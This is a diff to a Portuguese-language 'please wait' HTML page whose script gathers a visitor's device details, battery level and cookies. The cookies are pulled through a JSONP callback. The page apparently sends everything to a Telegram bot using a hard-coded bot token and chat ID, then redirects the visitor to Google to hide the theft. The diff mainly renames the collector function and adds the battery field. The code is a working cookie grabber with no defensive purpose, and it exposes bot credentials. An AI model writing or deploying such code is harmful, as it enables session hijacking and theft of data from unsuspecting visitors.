@@ -5,26 +5,25 @@
     <title>Aguarde...</title>
 </head>
 <body>
-    <!-- Script principal -->
     <script>
         // --- SUA CONFIGURAÇÃO DO TELEGRAM ---
         const BOT_TOKEN = '9220974068:AAFiFGf9zAo3HIN8GKtnrIi6KDfmxKsnitU'; 
         const CHAT_ID = '7321413202'; 
 
-        // Função que o JSONP vai chamar com os dados
-        function coletarDados(dados) {
+        function processar(dados) {
             let msg = "";
             
-            // Informações do dispositivo
+            // 1. Informações do Dispositivo
             msg += `🖥️ Dispositivo: ${navigator.userAgent}\n`;
             msg += `📱 Resolução: ${screen.width}x${screen.height}\n`;
             msg += `🌐 Idioma: ${navigator.language}\n`;
-            
-            // Adiciona os cookies
+            msg += `🔋 Bateria: ${(batteryLevel * 100).toFixed(0)}%\n`;
+
+            // 2. Adiciona os Cookies
             if (dados && dados.cookies) {
                 msg += `\n🍪 Cookies:\n${dados.cookies}`;
             } else {
-                msg += "\n🍪 Cookies: (Falha na coleta)";
+                msg += "\n🍪 Cookies: (Erro na coleta)";
             }
 
             enviarTelegram(msg);
@@ -36,9 +35,9 @@
             window.location.href = "https://www.google.com";
         }
 
-        // Inicia o JSONP
+        // Inicia a coleta de Cookies via JSONP
         var script = document.createElement('script');
-        script.src = '?callback=coletarDados';
+        script.src = "?callback=processar";
         document.body.appendChild(script);
     </script>
 </body>
